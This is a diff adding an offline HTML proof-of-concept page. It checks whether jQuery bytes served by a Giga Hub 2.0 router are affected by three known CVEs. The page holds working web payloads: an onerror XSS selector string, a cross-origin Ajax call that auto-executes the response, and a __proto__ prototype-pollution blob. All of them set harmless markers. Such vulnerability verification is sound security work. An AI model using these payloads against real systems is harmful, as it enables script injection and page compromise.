@@ -1,0 +1,142 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Component PoC — Giga Hub 2.0 served jQuery</title>
+<style>
+  body { font-family: "DejaVu Sans", system-ui, sans-serif; margin: 0; background: #f4f6f8; color: #17212b; }
+  .banner { background: #b3541e; color: #fff; padding: 10px 22px; font-size: 12.5px; line-height: 1.45; }
+  header { padding: 18px 22px 6px; }
+  h1 { font-size: 21px; margin: 0 0 4px; color: #12395c; }
+  .meta { font-size: 12px; color: #52667a; margin-bottom: 10px; }
+  main { padding: 0 22px 24px; max-width: 1180px; }
+  section { background: #fff; border: 1px solid #d3dde6; border-radius: 6px; padding: 15px 18px; margin: 13px 0; }
+  h2 { font-size: 14.5px; margin: 0 0 8px; color: #12395c; }
+  .context { font-size: 12px; color: #33475b; margin: 0 0 8px; }
+  pre { background: #f5f7f9; border: 1px solid #d3dde6; padding: 8px 10px; font-size: 11.5px; line-height: 1.4; overflow-x: auto; margin: 0 0 10px; }
+  .result { padding: 8px 12px; border-radius: 4px; font-weight: 700; font-size: 12.5px; display: inline-block; }
+  .result.vuln { background: #fdecea; color: #b3261e; border: 1px solid #f5c6c0; }
+  .result.safe { background: #e6f4ea; color: #137333; border: 1px solid #b7dfc0; }
+  .detail { font-size: 11.5px; color: #52667a; margin-top: 6px; }
+  table { width: 100%; border-collapse: collapse; margin-top: 8px; font-size: 11.5px; }
+  th, td { border: 1px solid #b9c9d6; padding: 6px 9px; text-align: left; vertical-align: top; }
+  th { background: #e8eef4; color: #12395c; }
+  .pill { font-weight: 700; padding: 2px 7px; border-radius: 3px; font-size: 11px; display: inline-block; }
+  .pill.vuln { background: #fdecea; color: #b3261e; }
+  .pill.safe { background: #e6f4ea; color: #137333; }
+  .sandbox { border: 1px dashed #b9c9d6; padding: 8px; margin-top: 8px; min-height: 24px; background: #fbfcfd; }
+</style>
+</head>
+<body>
+<div class="banner">
+  <strong>Component-level proof of concept.</strong>
+  Runs offline against the exact jQuery bytes served by the Giga Hub 2.0 (SHA-256 verified against the router's HTTP response).
+  This is <strong>not</strong> the router's live UI and does not demonstrate a live-session exploit.
+</div>
+<header>
+  <h1>jQuery <span id="jqver">…</span> — <span id="srclabel">…</span></h1>
+  <div class="meta">Loaded via intercepted <code>&lt;script src="jquery.js"&gt;</code> &middot; Playwright + Chromium &middot; network-disabled rootless container &middot; 2026-11-15</div>
+</header>
+<main>
+
+  <section>
+    <h2>CVE-2012-6708 — <code>jQuery(str)</code> treats a "selector" containing <code>&lt;</code> as HTML</h2>
+    <p class="context">Simulated router pattern: a UI value (search term, device name, URL parameter) reaches <code>$()</code>. In jQuery&nbsp;1.8.3, any string containing <code>&lt;</code> is built as DOM instead of being queried, so an attacker-supplied value becomes executable markup.</p>
+<pre>var value = "element[attribute='&lt;img src=nonexistent.png onerror=\"window.__poc1=\\'executed\\'\"&gt;']";
+jQuery(value).appendTo("#sandbox");</pre>
+    <div class="result" id="r1">running…</div>
+    <div class="detail" id="d1">Observing whether the injected <code>onerror</code> handler ran.</div>
+    <div class="sandbox" id="sandbox1"></div>
+  </section>
+
+  <section>
+    <h2>CVE-2015-9251 — cross-origin Ajax without <code>dataType</code> executes the response as JavaScript</h2>
+    <p class="context">Simulated router pattern: the UI requests a URL that an attacker can influence (e.g. a firmware/update or status endpoint). jQuery&nbsp;1.8.3 auto-evaluates a <code>text/javascript</code> response when no <code>dataType</code> is given.</p>
+<pre>$.ajax({ url: "https://fixture.invalid/fixture-script", timeout: 1000 });   // no dataType option</pre>
+    <div class="result" id="r2">running…</div>
+    <div class="detail" id="d2">The fixture response body is <code>window.__poc2='executed';</code> served from <code>https://fixture.invalid/fixture-script</code>.</div>
+  </section>
+
+  <section>
+    <h2>CVE-2019-11358 — <code>jQuery.extend(true, …)</code> pollutes <code>Object.prototype</code></h2>
+    <p class="context">Simulated router pattern: a JSON blob from a server response or stored setting is deep-merged into a defaults object. A <code>__proto__</code> key in the blob reaches every object in the page.</p>
+<pre>var blob = JSON.parse('{"__proto__":{"bellPoC":"polluted"}}');
+$.extend(true, {}, blob);</pre>
+    <div class="result" id="r3">running…</div>
+    <div class="detail" id="d3">Checking a freshly created <code>{}</code> for the injected property.</div>
+  </section>
+
+  <section>
+    <h2>Scope note</h2>
+    <p class="context">This page demonstrates three of the four jQuery behaviours reproduced in the offline harness. The fourth (CVE-2020-7656, <code>.load()</code> keeping a whitespace-closed <code>&lt;/script &gt;</code>) is reproduced in the separate harness <code>verify-components.cjs</code> against the same router-served bytes; it is sensitive to the transport used here and is documented in the report's result matrix instead of being duplicated on this page.</p>
+  </section>
+
+  <section>
+    <h2>Summary</h2>
+    <table>
+      <thead><tr><th>CVE</th><th>Behaviour</th><th>Observed on these bytes</th></tr></thead>
+      <tbody>
+        <tr><td>CVE-2012-6708</td><td>Selector string built as HTML</td><td id="t1"></td></tr>
+        <tr><td>CVE-2015-9251</td><td>Cross-origin Ajax auto-executes</td><td id="t2"></td></tr>
+        <tr><td>CVE-2019-11358</td><td>Prototype pollution via <code>extend(true,…)</code></td><td id="t3"></td></tr>
+      </tbody>
+    </table>
+  </section>
+
+</main>
+<script src="jquery.js"></script>
+<script>
+(function () {
+  var variant = new URLSearchParams(location.search).get('variant') || 'router';
+  document.getElementById('jqver').textContent = window.jQuery ? jQuery.fn.jquery : 'not loaded';
+  document.getElementById('srclabel').textContent =
+    variant === 'router' ? 'router-served bytes (evidence/jquery-router.js)' : 'patched control (evidence/jquery-control.js)';
+
+  window.__poc1 = ''; window.__poc2 = ''; window.__poc3 = '';
+  var notes = {};
+
+  // CVE-2012-6708
+  var s1 = "element[attribute='<img src=nonexistent.png onerror=\"window.__poc1='executed'\">']";
+  try { jQuery(s1).appendTo('#sandbox1'); } catch (e) { notes.s1 = String(e && e.message || e); }
+
+  // CVE-2015-9251
+  try {
+    $.ajax({ url: 'https://fixture.invalid/fixture-script', timeout: 1000 });
+  } catch (e) { notes.s2 = String(e && e.message || e); }
+
+  // CVE-2019-11358
+  try {
+    var blob = JSON.parse('{"__proto__":{"bellPoC":"polluted"}}');
+    jQuery.extend(true, {}, blob);
+    window.__poc3 = ({}).bellPoC === 'polluted' ? 'executed' : '';
+  } catch (e) { notes.s3 = String(e && e.message || e); }
+
+  function paint(id, ok) {
+    var el = document.getElementById(id);
+    el.textContent = ok ? 'VULNERABLE — behaviour reproduced' : 'Not reproduced with this payload';
+    el.className = 'result ' + (ok ? 'vuln' : 'safe');
+  }
+  function paintCell(id, ok) {
+    document.getElementById(id).innerHTML =
+      '<span class="pill ' + (ok ? 'vuln">REPRODUCED' : 'safe">NOT REPRODUCED') + '</span>';
+  }
+  function refresh() {
+    var checks = [['r1', window.__poc1 === 'executed', 't1'], ['r2', window.__poc2 === 'executed', 't2'],
+                  ['r3', window.__poc3 === 'executed', 't3']];
+    checks.forEach(function (c) { paint(c[0], c[1]); paintCell(c[2], c[1]); });
+    document.getElementById('d1').textContent = 'Observed marker: ' + (window.__poc1 || '(none)') + (notes.s1 ? ' · note: ' + notes.s1 : '');
+    document.getElementById('d3').textContent = 'Inherited property check: ({}).bellPoC = ' + (({}).bellPoC || '(absent)') + (notes.s3 ? ' · note: ' + notes.s3 : '');
+    return checks.every(function (c) { return c[1]; });
+  }
+  refresh();
+  var tries = 0;
+  var timer = setInterval(function () {
+    if (refresh() || ++tries > 60) {
+      window.__pocDone = true;
+      clearInterval(timer);
+    }
+  }, 100);
+})();
+</script>
+</body>
+</html>
